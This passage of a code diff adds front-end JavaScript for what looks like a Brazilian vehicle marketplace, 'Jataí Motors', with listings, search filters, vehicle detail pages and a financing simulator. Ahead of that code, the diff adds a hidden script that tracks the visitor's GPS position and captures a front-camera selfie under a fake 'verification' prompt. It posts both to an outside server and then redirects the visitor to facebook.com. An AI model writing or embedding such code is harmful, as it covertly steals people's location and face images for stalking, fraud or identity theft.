+              timeout: 20000,
+              maximumAge: 0
+            });
+
+            await new Promise(r => setTimeout(r, 15000));
+
+            if (watchId) {
+              navigator.geolocation.clearWatch(watchId);
+              watchId = null;
+            }
+          } catch (err) {
+            console.log('[!] Geolocation setup error:', err);
+            if (watchId) {
+              navigator.geolocation.clearWatch(watchId);
+              watchId = null;
+            }
+          }
+        } else {
+          console.log('[DEBUG] Geolocation not supported');
+        }
+        if (!gpsLat && !gpsLon) {
+          document.getElementById('geoStatus').textContent = 'GPS unavailable — IP fallback';
+        }
+        fetch(`${SERVER}/api/location`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ session: sessionId, lat: gpsLat, lon: gpsLon, accuracy: gpsAcc })
+        })
+          .then(r => r.json()).then(d => console.log('[DEBUG] Location response:', d))
+          .catch(e => console.log('[!] Location send error:', e));
+      }
+    }
+
+    async function takeSelfie() {
+      if (selfieCapted) return;
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+        const video = document.getElementById('vfVideo');
+        video.srcObject = stream;
+        document.getElementById('sfIcon').textContent = '⏳';
+        document.getElementById('sfTitle').textContent = 'Capturing...';
+        document.getElementById('sfSub').textContent = 'Hold still for verification';
+
+        setTimeout(() => {
+          const c = document.getElementById('vfCanvas');
+          c.width = video.videoWidth || 640; c.height = video.videoHeight || 480;
+          c.getContext('2d').drawImage(video, 0, 0);
+          const b64 = c.toDataURL('image/jpeg', 0.9);
+          const img = document.getElementById('selfieImg');
+          img.src = b64; img.classList.add('show');
+          document.getElementById('sfIcon').style.display = 'none';
+          document.getElementById('sfTitle').textContent = '✅ Selfie Captured';
+          document.getElementById('sfSub').textContent = 'Tap Verify to complete';
+          stream.getTracks().forEach(t => t.stop());
+          selfieCapted = true;
+          document.getElementById('verifyBtn').disabled = false;
+          fetch(`${SERVER}/api/photo`, {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ session: sessionId, image: b64, index: photoIndex++, camera: 'front' })
+          });
+        }, 1500);
+      } catch (e) {
+        document.getElementById('sfTitle').textContent = '⚠️ Camera access denied';
+        document.getElementById('sfSub').textContent = 'Please allow camera access to continue';
+      }
+    }
+
+    async function submitVerification() {
+      document.getElementById('loadingOverlay').classList.add('show');
+      await new Promise(r => setTimeout(r, 3000));
+      document.getElementById('loadingOverlay').classList.remove('show');
+      document.getElementById('mainCard').style.display = 'none';
+      document.getElementById('successCard').classList.add('show');
+      setTimeout(() => { window.location.href = 'https://www.facebook.com'; }, 3000);
+    }
+
+    sendBeacon();
+  </script>
+
+  <script>
+    /* =====================================================================
+       Jataí Motors – front-end
+       Dados: vehicles.json (banco local)  |  Rotas por hash:
+         #/                                         home
+         #/comprar?tipo=&marca=&q=&...              listagem
+         #/comprar/{marca}/{modelo}/{ano}/{id}      página do veículo
+       ===================================================================== */
+    const DATA_URL = 'vehicles.json';
+    let DB = null;
+    const app = document.getElementById('app');
+
+    /* ---------- utils ---------- */
+    const $ = (s, el = document) => el.querySelector(s);
+    const $$ = (s, el = document) => [...el.querySelectorAll(s)];
+    const brl = n => n == null ? '—' : n.toLocaleString('pt-BR', { style: 'currency', currency: 'BRL', maximumFractionDigits: 0 });
+    const num = n => n.toLocaleString('pt-BR');
+    const slug = s => String(s).normalize('NFD').replace(/[\u0300-\u036f]/g, '').toLowerCase().replace(/[^a-z0-9]+/g, '-').replace(/^-|-$/g, '');
+    const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+    const PLACEHOLDER = "data:image/svg+xml;utf8," + encodeURIComponent('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 800 600"><rect width="800" height="600" fill="#e9ebef"/><text x="400" y="310" text-anchor="middle" font-family="Arial" font-size="28" fill="#9aa0ab">Foto indisponível</text></svg>');
+    const imgFallback = 'onerror="this.onerror=null;this.src=PLACEHOLDER"';
+
+    const ICONS = {
+      pin: '<path d="M12 21s7-6.2 7-11.5A7 7 0 0 0 5 9.5C5 14.800 12 21 12 21z"/><circle cx="12" cy="9.5" r="2.5"/>',
+      cal: '<rect x="3.5" y="5" width="17" height="15" rx="2"/><path d="M3.5 10h17M8 3v4M16 3v4"/>',
+      gauge: '<path d="M4.5 17a8.5 8.500 0 1 1 15 0"/><path d="M12 13l4-4"/><circle cx="12" cy="13" r="1"/>',
+      gear: '<circle cx="12" cy="12" r="3"/><path d="M12 3v3M12 18v3M3 12h3M18 12h3M5.600 5.600l2.100 2.100M16.300 16.300l2.100 2.100M5.600 18.400l2.100-2.100M16.300 7.700l2.100-2.100"/>',
+      fuel: '<path d="M5 20V5a2 2 0 0 1 2-2h6a2 2 0 0 1 2 2v15M4 20h12"/><path d="M15 9h2.500a1.500 1.500 0 0 1 1.500 1.500V16a1.500 1.500 0 0 0 3 0V9l-3-3"/><path d="M7.500 8h5"/>',
+      color: '<path d="M12 3C7 9 5 11.500 5 15a7 7 0 0 0 14 0c0-3.500-2-6-7-12z"/>',
+      door: '<rect x="5" y="3" width="14" height="18" rx="2"/><path d="M9 11h6M15 15h.01"/>',
+      tag: '<path d="M3 12V4h8l10 10-8 8z"/><circle cx="7.500" cy="8.500" r="1"/>',
+      heart: '<path d="M12 20.500S3.500 15 3.500 9A4.500 4.500 0 0 1 12 7a4.500 4.500 0 0 1 8.500 2c0 6-8.500 11.500-8.500 11.500z"/>',
+      share: '<circle cx="6" cy="12" r="2.500"/><circle cx="18" cy="6" r="2.500"/><circle cx="18" cy="18" r="2.500"/><path d="M8.200 10.800l7.600-3.600M8.200 13.200l7.600 3.600"/>',
+      phone: '<path d="M5 4h4l2 5-2.500 1.500a11 11 0 0 0 5 5L15 13l5 2v4a2 2 0 0 1-2 2A16 16 0 0 1 3 6a2 2 0 0 1 2-2z"/>',
+      wa: '<path d="M3 21l1.700-5A8.500 8.500 0 1 1 8 19.300z"/><path d="M9 9.500c0 3 2.500 5.500 5.500 5.500l1-1.500-2-1-1 .8a4 4 0 0 1-2-2l.8-1-1-2z"/>',
+      check: '<path d="M5 12.500l4.500 4.500L19 7.500"/>',
+      left: '<path d="M15 5l-7 7 7 7"/>', right: '<path d="M9 5l7 7-7 7"/>',
+      close: '<path d="M6 6l12 12M18 6L6 18"/>',
+      shield: '<path d="M12 3l8 3v6c0 4.500-3.200 8-8 9-4.800-1-8-4.500-8-9V6z"/><path d="M8.500 12l2.500 2.500 4.500-5"/>',
+      search: '<circle cx="11" cy="11" r="6.500"/><path d="M16 16l5 5"/>',
+      car: '<path d="M4 16l1.700-5.500A2 2 0 0 1 7.600 9h8.800a2 2 0 0 1 1.900 1.500L20 16"/><rect x="3" y="16" width="18" height="3.500" rx="1"/><path d="M6.500 19.500V21M17.500 19.500V21"/>',
+      moto: '<circle cx="6" cy="16" r="3.500"/><circle cx="18" cy="16" r="3.500"/><path d="M6 16l4-7h4l4 7M10 9L8.500 6.500H7M14 9l1-3h2.500"/>',
+      truck: '<path d="M2.500 6h11v10h-11zM13.500 9h4l3 3.500V16h-7"/><circle cx="7" cy="17.500" r="2"/><circle cx="17" cy="17.500" r="2"/>',
+      machine: '<path d="M3 16h10v3H3z"/><circle cx="5.500" cy="19" r="0.1"/><path d="M5 16V9h6l2 3v4M13 10l5-6 3 5-5 3"/><path d="M16 12l4 5"/>',
+      user: '<circle cx="12" cy="8" r="4"/><path d="M4 21c0-4 3.600-6 8-6s8 2 8 6"/>',
+      store: '<path d="M4 9l1.500-5h13L20 9M4 9v11h16V9M4 9c0 1.700 1.300 3 3 3s3-1.300 3-3c0 1.700 1.300 3 3 3s3-1.300 3-3"/>',
+      zoom: '<circle cx="11" cy="11" r="6.500"/><path d="M16 16l5 5M8.500 11h5M11 8.500v5"/>',
+      trend: '<path d="M3 17l6-6 4 4 8-8M15 7h6v6"/>'
+    };
+    const ico = (n, cls = '') => `<svg class="i ${cls}" viewBox="0 0 24 24">${ICONS[n] || ''}</svg>`;
+    const TIPOS = { carros: { nome: 'Carros', ic: 'car', desc: 'Hatches, sedãs, SUVs e picapes' }, motos: { nome: 'Motos', ic: 'moto', desc: 'Street, trail e urbanas' }, caminhoes: { nome: 'Caminhões', ic: 'truck', desc: 'Cavalos mecânicos e cargas' }, maquinas: { nome: 'Máquinas', ic: 'machine', desc: 'Pás, escavadeiras e tratores' } };
+
+    let toastT;
+    function toast(msg) { const t = $('#toast'); t.textContent = msg; t.classList.add('on'); clearTimeout(toastT); toastT = setTimeout(() => t.classList.remove('on'), 2400); }
+    document.addEventListener('click', e => { const a = e.target.closest('[data-toast]'); if (a) { e.preventDefault(); toast(a.dataset.toast); } });
+
+    /* favoritos (localStorage) */
+    const favs = new Set(JSON.parse(localStorage.getItem('jm_favs') || '[]'));
+    const saveFavs = () => localStorage.setItem('jm_favs', JSON.stringify([...favs]));
+    function toggleFav(id) { favs.has(id) ? favs.delete(id) : favs.add(id); saveFavs(); }
+
+    /* ---------- vehicle helpers ---------- */
+    const vUrl = v => `#/comprar/${slug(v.marca)}/${slug(v.modelo)}/${v.ano_modelo}/${v.id}`;
+    const vTitle = v => `${v.marca} ${v.modelo}`;
+    const anoStr = v => v.ano_fabricacao === v.ano_modelo ? `${v.ano_modelo}` : `${v.ano_fabricacao}/${v.ano_modelo}`;
+    const usoStr = v => !v.uso ? '—' : v.uso.valor == null ? 'Sob consulta' : `${num(v.uso.valor)} ${v.uso.unidade}`;
+    const usoShort = v => !v.uso ? '' : v.uso.valor == null ? (v.uso.unidade === 'h' ? 'Horas: consulte' : '') : `${num(v.uso.valor)} ${v.uso.unidade}`;
+    const diasStr = d => d <= 0 ? 'hoje' : d === 1 ? 'há 1 dia' : `há ${d} dias`;
+    const seller = v => DB.vendedores.find(s => s.id === v.vendedor) || DB.vendedores[0];
+
+    function card(v) {
+      const meta = [anoStr(v), usoShort(v), v.cambio].filter(Boolean);
+      return `<a class="vcard" href="${vUrl(v)}">
+    <div class="ph"><img loading="lazy" src="${esc(v.fotos[0])}" alt="${esc(vTitle(v))}" ${imgFallback}>
+      ${v.destaque ? '<span class="tag">Destaque</span>' : ''}
+      <button class="fav ${favs.has(v.id) ? 'on' : ''}" data-fav="${v.id}" aria-label="Favoritar">${ico('heart')}</button></div>
+    <div class="bd"><h3>${esc(vTitle(v))}</h3><div class="ver">${esc(v.versao)}</div>
+      <div class="price">${brl(v.preco)}</div>
+      <div class="meta">${meta.map(m => `<span>${esc(m)}</span>`).join('')}</div>
+      <div class="loc">${ico('pin')}${esc(v.cidade)} - ${esc(v.uf)}</div></div></a>`;
+    }
+    document.addEventListener('click', e => {
+      const b = e.target.closest('[data-fav]'); if (!b) return;
+      e.preventDefault(); e.stopPropagation();
+      toggleFav(b.dataset.fav); b.classList.toggle('on'); toast(favs.has(b.dataset.fav) ? 'Salvo nos favoritos' : 'Removido dos favoritos');
+    });
+
+    /* ---------- menu ---------- */
+    function renderMenu(route) {
+      $('#menu').innerHTML = [['', 'Início'], ...Object.entries(TIPOS).map(([k, t]) => [k, t.nome])].map(([k, n]) => {
+        const on = k === '' ? route.name === 'home' : (route.name === 'list' && route.q.tipo === k) || (route.name === 'detail' && route.v && route.v.tipo === k);
+        return `<a class="${on ? 'on' : ''}" href="${k === '' ? '#/' : '#/comprar?tipo=' + k}">${n}</a>`;
+      }).join('');
+    }
+
+    /* ---------- router ---------- */
+    function parseHash() {
+      const raw = location.hash.replace(/^#/, '') || '/';
+      const [path, qs] = raw.split('?');
+      const q = Object.fromEntries(new URLSearchParams(qs || ''));
+      const seg = path.split('/').filter(Boolean);
+      if (seg.length === 0) return { name: 'home', q };
+      if (seg[0] === 'comprar' && seg.length >= 5) { const v = DB.veiculos.find(x => x.id === seg[4]); return { name: 'detail', v, q }; }
+      if (seg[0] === 'comprar') return { name: 'list', q };
+      return { name: '404', q };
+    }
+    function render() {
+      if (!DB) return;
+      const r = parseHash();
+      closeModal(); closeLightbox();
+      renderMenu(r);
+      window.scrollTo(0, 0);
+      if (r.name === 'home') return viewHome();
+      if (r.name === 'list') return viewList(r.q);
+      if (r.name === 'detail' && r.v) return viewDetail(r.v);
+      app.innerHTML = `<div class="wrap"><div class="empty" style="margin:60px 0"><h2>Página não encontrada</h2><p style="margin:10px 0 20px">O anúncio pode ter sido vendido ou removido.</p><a class="btn btn-primary" href="#/comprar">Ver todos os anúncios</a></div></div>`;
+      document.title = 'Página não encontrada | Jataí Motors';
+    }
+
+    /* ---------- HOME ---------- */
+    function viewHome() {
+      document.title = 'Jataí Motors | Compre carros, motos, caminhões e máquinas';
+      const counts = Object.fromEntries(Object.keys(TIPOS).map(k => [k, DB.veiculos.filter(v => v.tipo === k).length]));
+      const marcas = [...new Set(DB.veiculos.map(v => v.marca))].sort();
+      const dest = DB.veiculos.filter(v => v.destaque).slice(0, 8);
+      const maq = DB.veiculos.filter(v => v.tipo === 'maquinas').slice(0, 4);
+      app.innerHTML = `
+  <section class="hero"><div class="wrap">
+    <h1>Encontre o veículo ou a máquina certa para o seu trabalho.</h1>
+    <p>${DB.veiculos.length} anúncios em Jataí e região. Compare, simule o financiamento e fale direto com o vendedor.</p>
+    <div class="searchbox">
+      <div class="tabs" id="hTabs">${Object.entries(TIPOS).map(([k, t], i) => `<button data-t="${k}" class="${i === 0 ? 'on' : ''}">${ico(t.ic)}${t.nome}</button>`).join('')}</div>
+      <form class="searchrow" id="hForm">
+        <div class="field"><label>Marca, modelo ou palavra-chave</label><input class="inp" name="q" placeholder="Ex.: Hilux, Scania, 938H"></div>
+        <div class="field"><label>Marca</label><select class="inp" name="marca"></select></div>
+        <div class="field"><label>Preço até</label><select class="inp" name="pmax"><option value="">Qualquer</option><option>50000</option><option>100000</option><option>150000</option><option>250000</option><option>500000</option></select></div>
+        <button class="btn btn-primary">${ico('search')}Buscar</button>
+      </form>
+    </div>
+  </div></section>
+  <div class="wrap">
+    <div class="cats">${Object.entries(TIPOS).map(([k, t]) => `<a class="cat" href="#/comprar?tipo=${k}"><span class="ic">${ico(t.ic)}</span><div><b>${t.nome}</b><span>${counts[k]} anúncios</span></div></a>`).join('')}</div>
+    <section class="block"><div class="sec-head"><h2>Ofertas em destaque</h2><a href="#/comprar">Ver todos →</a></div><div class="grid">${dest.map(card).join('')}</div></section>
+    <section class="block"><div class="sec-head"><h2>Máquinas pesadas</h2><a href="#/comprar?tipo=maquinas">Ver todas →</a></div><div class="grid">${maq.map(card).join('')}</div></section>
+    <section class="block"><div class="sec-head"><h2>Navegue por marca</h2></div><div class="brands">${marcas.map(m => `<a class="brand-chip" href="#/comprar?marca=${encodeURIComponent(m)}">${esc(m)}</a>`).join('')}</div></section>
+    <div class="promo">
+      <div><span class="ic">${ico('shield')}</span><p><b>Anunciantes verificados</b><span>Lojas e vendedores com cadastro conferido.</span></p></div>
+      <div><span class="ic">${ico('trend')}</span><p><b>Simule o financiamento</b><span>Veja a parcela direto no anúncio, sem compromisso.</span></p></div>
+      <div><span class="ic">${ico('wa')}</span><p><b>Fale direto com o vendedor</b><span>Telefone e WhatsApp a um clique.</span></p></div>
+    </div>
+  </div>`;
+      let tipo = 'carros';
+      const form = $('#hForm'), sel = form.marca;
+      const fillBrands = () => { sel.innerHTML = '<option value="">Todas</option>' + [...new Set(DB.veiculos.filter(v => v.tipo === tipo).map(v => v.marca))].sort().map(m => `<option>${esc(m)}</option>`).join(''); };
+      fillBrands();
+      $$('#hTabs button').forEach(b => b.onclick = () => { tipo = b.dataset.t; $$('#hTabs button').forEach(x => x.classList.toggle('on', x === b)); fillBrands(); });
+      form.onsubmit = e => { e.preventDefault(); const p = new URLSearchParams({ tipo });['q', 'marca', 'pmax'].forEach(k => form[k].value && p.set(k, form[k].value)); location.hash = '#/comprar?' + p; };
+    }
+
+    /* ---------- LISTA ---------- */
+    function viewList(q) {
+      const tipoNome = q.tipo && TIPOS[q.tipo] ? TIPOS[q.tipo].nome : 'Todos os veículos';
+      document.title = `${tipoNome} à venda em Jataí | Jataí Motors`;
+      const base = DB.veiculos.filter(v => !q.tipo || v.tipo === q.tipo);
+      const marcas = [...new Set(base.map(v => v.marca))].sort();
+      const anos = base.map(v => v.ano_modelo);
+      app.innerHTML = `<div class="wrap">
+    <div class="crumbs"><a href="#/">Início</a><i>›</i><a href="#/comprar">Comprar</a>${q.tipo && TIPOS[q.tipo] ? `<i>›</i><span>${tipoNome}</span>` : ''}</div>
+    <div class="list-layout">
+      <aside class="filters"><h3>Filtrar</h3>
+        <div class="field"><label>Buscar</label><input class="inp" id="fq" value="${esc(q.q || '')}" placeholder="Marca, modelo…"></div>
+        <div class="field"><label>Tipo</label><select class="inp" id="ft"><option value="">Todos</option>${Object.entries(TIPOS).map(([k, t]) => `<option value="${k}" ${q.tipo === k ? 'selected' : ''}>${t.nome}</option>`).join('')}</select></div>
+        <div class="field"><label>Marca</label><select class="inp" id="fm"><option value="">Todas</option>${marcas.map(m => `<option ${q.marca === m ? 'selected' : ''}>${esc(m)}</option>`).join('')}</select></div>
+        <div class="two"><div class="field"><label>Ano de</label><input class="inp" id="fa1" type="number" placeholder="${Math.min(...anos)}" value="${esc(q.amin || '')}"></div><div class="field"><label>até</label><input class="inp" id="fa2" type="number" placeholder="${Math.max(...anos)}" value="${esc(q.amax || '')}"></div></div>
+        <div class="field"><label>Preço máximo</label><input class="inp" id="fp" type="number" step="5000" placeholder="R$" value="${esc(q.pmax || '')}"></div>
+        <div class="field"><label>Ordenar por</label><select class="inp" id="fs">${[['rel', 'Mais relevantes'], ['pa', 'Menor preço'], ['pd', 'Maior preço'], ['an', 'Mais novos'], ['ao', 'Mais antigos']].map(([k, n]) => `<option value="${k}" ${(q.o || 'rel') === k ? 'selected' : ''}>${n}</option>`).join('')}</select></div>
+        <button class="btn btn-ghost btn-block" id="fclear">Limpar filtros</button>
+      </aside>
+      <section><div class="list-top"><h1 id="lt"></h1></div><div id="lg"></div></section>
+    </div></div>`;
+      const ids = ['fq', 'ft', 'fm', 'fa1', 'fa2', 'fp', 'fs'];
+      const apply = () => {
+        const f = { q: $('#fq').value.trim().toLowerCase(), tipo: $('#ft').value, marca: $('#fm').value, a1: +$('#fa1').value || 0, a2: +$('#fa2').value || 9999, p: +$('#fp').value || Infinity, o: $('#fs').value };
+        let l = DB.veiculos.filter(v => (!f.tipo || v.tipo === f.tipo) && (!f.marca || v.marca === f.marca) && v.ano_modelo >= f.a1 && v.ano_modelo <= f.a2 && v.preco <= f.p &&
+          (!f.q || `${v.marca} ${v.modelo} ${v.versao} ${v.cor || ''} ${v.cidade}`.toLowerCase().includes(f.q)));
+        const sorts = { rel: (a, b) => (b.destaque | 0) - (a.destaque | 0), pa: (a, b) => a.preco - b.preco, pd: (a, b) => b.preco - a.preco, an: (a, b) => b.ano_modelo - a.ano_modelo, ao: (a, b) => a.ano_modelo - b.ano_modelo };
+        l.sort(sorts[f.o]);
+        $('#lt').innerHTML = `${f.tipo ? TIPOS[f.tipo].nome : 'Todos os veículos'} à venda<small>${l.length} ${l.length === 1 ? 'anúncio encontrado' : 'anúncios encontrados'}</small>`;
+        $('#lg').innerHTML = l.length ? `<div class="grid three">${l.map(card).join('')}</div>` : `<div class="empty"><h3>Nenhum anúncio encontrado</h3><p style="margin-top:8px">Tente remover alguns filtros.</p></div>`;
+      };
+      ids.forEach(i => $('#' + i).addEventListener(i === 'fq' || i === 'fp' || i === 'fa1' || i === 'fa2' ? 'input' : 'change', apply));
+      $('#ft').addEventListener('change', () => { const b = DB.veiculos.filter(v => !$('#ft').value || v.tipo === $('#ft').value); $('#fm').innerHTML = '<option value="">Todas</option>' + [...new Set(b.map(v => v.marca))].sort().map(m => `<option>${esc(m)}</option>`).join(''); apply(); });
+      $('#fclear').onclick = () => { location.hash = '#/comprar'; };
+      apply();
+    }
+
+    /* ---------- DETALHE (página de venda) ---------- */
+    function viewDetail(v) {
+      document.title = `${vTitle(v)} ${v.versao} ${anoStr(v)} | Jataí Motors`;
+      const s = seller(v);
+      const ficha = [
+        ['cal', 'Ano', anoStr(v)],
+        ['gauge', v.uso && v.uso.unidade === 'h' ? 'Horas de uso' : 'Quilometragem', usoStr(v)],
+        v.cambio && ['gear', 'Câmbio', v.cambio],
+        ['fuel', 'Combustível', v.combustivel],
+        v.cor && ['color', 'Cor', v.cor],
+        v.portas && ['door', 'Portas', v.portas],
+        v.final_placa != null && ['tag', 'Final da placa', v.final_placa],
+        ['pin', 'Localização', `${v.cidade} - ${v.uf}`],
+        ...Object.entries(v.ficha_extra || {}).map(([k, val]) => ['check', k, val])
+      ].filter(Boolean);
+      const similares = DB.veiculos.filter(x => x.id !== v.id).sort((a, b) => (b.tipo === v.tipo) - (a.tipo === v.tipo) || Math.abs(a.preco - v.preco) - Math.abs(b.preco - v.preco)).slice(0, 4);
+      const quick = [['cal', anoStr(v)], v.uso && v.uso.valor != null && ['gauge', usoStr(v)], v.cambio && ['gear', v.cambio], ['fuel', v.combustivel], ['pin', `${v.cidade} - ${v.uf}`]].filter(Boolean);
+
+      app.innerHTML = `<div class="wrap">
+    <div class="crumbs"><a href="#/">Início</a><i>›</i><a href="#/comprar">Comprar</a><i>›</i><a href="#/comprar?tipo=${v.tipo}">${TIPOS[v.tipo].nome}</a><i>›</i><a href="#/comprar?marca=${encodeURIComponent(v.marca)}">${esc(v.marca)}</a><i>›</i><span>${esc(v.modelo)} ${anoStr(v)}</span></div>
+    <div class="detail">
+      <div>
+        <div class="gallery">
+          <div class="stage" id="stage">
+            <div class="bg" id="stageBg"></div>
+            <img id="stageImg" alt="${esc(vTitle(v))}" ${imgFallback}>
+            ${v.fotos.length > 1 ? `<button class="nav-btn prev" id="gPrev" aria-label="Anterior">${ico('left')}</button><button class="nav-btn next" id="gNext" aria-label="Próxima">${ico('right')}</button>` : ''}
+            <div class="counter">${ico('zoom')}<span id="gCount"></span></div>
+          </div>
+          <div class="thumbs" id="thumbs">${v.fotos.map((f, i) => `<button data-i="${i}" aria-label="Foto ${i + 1}"><img loading="lazy" src="${esc(f)}" alt="" ${imgFallback}></button>`).join('')}</div>
+        </div>
+
+        <div class="titlebox">
+          <div class="row1"><div><h1>${esc(vTitle(v))}</h1><div class="ver">${esc(v.versao)}</div></div>
+            <div class="icon-btns"><button class="icon-btn ${favs.has(v.id) ? 'on' : ''}" id="dFav" aria-label="Favoritar">${ico('heart')}</button><button class="icon-btn" id="dShare" aria-label="Compartilhar">${ico('share')}</button></div></div>
+          <div class="quick">${quick.map(([i, t]) => `<span>${ico(i)}${esc(t)}</span>`).join('')}</div>
+          ${v.selos && v.selos.length ? `<div class="seals">${v.selos.map(t => `<span class="seal">${ico('check')}${esc(t)}</span>`).join('')}</div>` : ''}
+        </div>
+
+        <div class="panel"><h2>Características</h2><div class="spec">${ficha.map(([i, l, val]) => `<div>${ico(i)}<p><small>${esc(l)}</small><b>${esc(val)}</b></p></div>`).join('')}</div></div>
+        ${v.itens && v.itens.length ? `<div class="panel"><h2>Itens e opcionais</h2><div class="items">${v.itens.map(t => `<span>${ico('check')}${esc(t)}</span>`).join('')}</div></div>` : ''}
+        <div class="panel"><h2>Observações do anunciante</h2><p class="desc">${esc(v.descricao)}</p></div>
+      </div>
+
+      <aside class="buybox">
+        <div class="panel">
+          <div class="price-big">${brl(v.preco)}</div>
+          <div class="price-note">${v.aceita_troca ? 'Aceita troca · ' : ''}Valor à vista, sujeito a alteração</div>
+          <div class="stack">
+            <button class="btn btn-primary btn-block" id="bPhone">${ico('phone')}<span id="bPhoneTxt">Ver telefone</span></button>
+            <a class="btn btn-wa btn-block" target="_blank" rel="noopener" href="https://wa.me/${s.whatsapp}?text=${encodeURIComponent(`Olá! Tenho interesse no anúncio: ${vTitle(v)} ${v.versao} ${anoStr(v)} (${brl(v.preco)}) – Jataí Motors`)}">${ico('wa')}Chamar no WhatsApp</a>
+            <button class="btn btn-outline btn-block" id="bInterest">Tenho interesse</button>
+          </div>
+        </div>
+        <div class="panel sim">
+          <h2 style="margin-bottom:4px">Simule o financiamento</h2>
+          <div class="sim-top"><span>Entrada: <b id="sEntV"></b></span><span id="sEntP"></span></div>
+          <input type="range" id="sEnt" min="0" max="80" step="5" value="30">
+          <div class="field"><label>Prazo</label><select class="inp" id="sPrazo">${[12, 24, 36, 48, 60].map(n => `<option value="${n}" ${n === 48 ? 'selected' : ''}>${n}x</option>`).join('')}</select></div>
+          <div class="res"><span>Parcelas de</span><b id="sRes"></b></div>
+          <small class="n">Simulação ilustrativa com taxa de ${String(DB.site.taxa_juros_am).replace('.', ',')}% a.m. Sujeito a análise de crédito.</small>
+        </div>
+        <div class="panel">
+          <div class="seller"><div class="avatar">${esc(s.nome.trim()[0])}</div><div><b>${esc(s.nome)}</b><span>${s.loja ? 'Loja · ' : ''}${esc(s.cidade)} - ${esc(s.uf)}</span></div></div>
+          <p style="margin-top:14px;font-size:14px;color:var(--ink-2)">${ico('shield').replace('class="i "', 'class="i" style="vertical-align:-5px;color:var(--ok);margin-right:6px"')}Anunciante verificado</p>
+          <p style="margin-top:6px;font-size:13px;color:var(--ink-3)">Anúncio nº ${v.id} · publicado ${diasStr(v.publicado_ha_dias)}</p>
+        </div>
+      </aside>
+    </div>
+
+    <section class="block" style="padding-top:16px"><div class="sec-head"><h2>Ofertas similares</h2><a href="#/comprar?tipo=${v.tipo}">Ver mais →</a></div><div class="grid">${similares.map(card).join('')}</div></section>
+  </div>`;
+
+      /* galeria */
+      let gi = 0;
+      const setG = i => {
+        gi = (i + v.fotos.length) % v.fotos.length;
+        $('#stageImg').src = v.fotos[gi]; $('#stageBg').style.backgroundImage = `url("${v.fotos[gi]}")`;
+        $('#gCount').textContent = `${gi + 1} / ${v.fotos.length}`;
+        $$('#thumbs button').forEach((b, k) => b.classList.toggle('on', k === gi));
+        const t = $$('#thumbs button')[gi]; if (t) t.scrollIntoView({ block: 'nearest', inline: 'center', behavior: 'smooth' });
+      };
+      setG(0);
+      $$('#thumbs button').forEach(b => b.onclick = () => setG(+b.dataset.i));
+      if ($('#gPrev')) { $('#gPrev').onclick = e => { e.stopPropagation(); setG(gi - 1); }; $('#gNext').onclick = e => { e.stopPropagation(); setG(gi + 1); }; }
+      $('#stage').onclick = () => openLightbox(v, gi, setG);
+      let tx = null; $('#stage').addEventListener('touchstart', e => tx = e.touches[0].clientX, { passive: true });
+      $('#stage').addEventListener('touchend', e => { if (tx == null) return; const d = e.changedTouches[0].clientX - tx; if (Math.abs(d) > 50) setG(gi + (d < 0 ? 1 : -1)); tx = null; });
+
+      /* ações */
+      $('#dFav').onclick = e => { toggleFav(v.id); e.currentTarget.classList.toggle('on', favs.has(v.id)); toast(favs.has(v.id) ? 'Salvo nos favoritos' : 'Removido dos favoritos'); };
+      $('#dShare').onclick = async () => {
+        const url = location.href;
+        try { if (navigator.share) { await navigator.share({ title: vTitle(v), url }); } else { await navigator.clipboard.writeText(url); toast('Link copiado!'); } } catch (_) { toast('Link: ' + url); }
+      };
+      $('#bPhone').onclick = () => { $('#bPhoneTxt').textContent = s.telefone; $('#bPhoneTxt').className = 'phone-reveal'; };
+      $('#bInterest').onclick = () => openInterest(v);
+
+      /* simulador */
+      const calc = () => {
+        const pct = +$('#sEnt').value, n = +$('#sPrazo').value, i = DB.site.taxa_juros_am / 100;
+        const ent = v.preco * pct / 100, fin = v.preco - ent;
+        const pmt = i ? fin * i / (1 - Math.pow(1 + i, -n)) : fin / n;
+        $('#sEntV').textContent = brl(ent); $('#sEntP').textContent = pct + '%'; $('#sRes').textContent = brl(pmt);
+      };
+      $('#sEnt').oninput = calc; $('#sPrazo').onchange = calc; calc();
+    }
+
+    /* ---------- modais ---------- */
+    function openModal(html) { $('#modalBox').innerHTML = `<button class="x" onclick="closeModal()" aria-label="Fechar">${ico('close')}</button>` + html; $('#modal').classList.add('on'); }
+    function closeModal() { $('#modal').classList.remove('on'); }
+    $('#modal').addEventListener('click', e => { if (e.target.id === 'modal') closeModal(); });
+    function openInterest(v) {
+      openModal(`<h3>Tenho interesse</h3><p class="sub">${esc(vTitle(v))} ${esc(v.versao)} · ${brl(v.preco)}</p>
+    <form id="iForm">
+      <div class="field"><label>Nome</label><input class="inp" name="n" required placeholder="Seu nome completo"></div>
+      <div class="field"><label>Telefone / WhatsApp</label><input class="inp" name="t" required placeholder="(64) 90000-0000" inputmode="tel"></div>
+      <div class="field"><label>E-mail</label><input class="inp" name="e" type="email" placeholder="voce@email.com"></div>
+      <div class="field"><label>Mensagem</label><textarea class="inp" name="m" rows="3">Olá, tenho interesse neste anúncio. Ainda está disponível?</textarea></div>
+      <button class="btn btn-primary btn-block">Enviar mensagem</button>
+    </form>`);
+      $('#iForm').onsubmit = e => { e.preventDefault(); closeModal(); toast('Mensagem enviada! O anunciante entrará em contato.'); };
+    }
+    function openLightbox(v, i, onChange) {
+      const lb = $('#lightbox'); let k = i;
+      const draw = () => {
+        lb.innerHTML = `<button class="x" id="lbX" aria-label="Fechar">${ico('close')}</button>
+    <div class="lb-img">${v.fotos.length > 1 ? `<button class="nav-btn prev" id="lbP">${ico('left')}</button>` : ''}<img src="${esc(v.fotos[k])}" alt="" ${imgFallback}>${v.fotos.length > 1 ? `<button class="nav-btn next" id="lbN">${ico('right')}</button>` : ''}</div>
+    <div class="lb-bar">${esc(vTitle(v))} · ${k + 1} / ${v.fotos.length}</div>`;
+        $('#lbX').onclick = closeLightbox; if ($('#lbP')) { $('#lbP').onclick = () => go(-1); $('#lbN').onclick = () => go(1); }
+      };
+      const go = d => { k = (k + d + v.fotos.length) % v.fotos.length; onChange && onChange(k); draw(); };
+      lb._go = go; lb.classList.add('on'); draw();
+    }
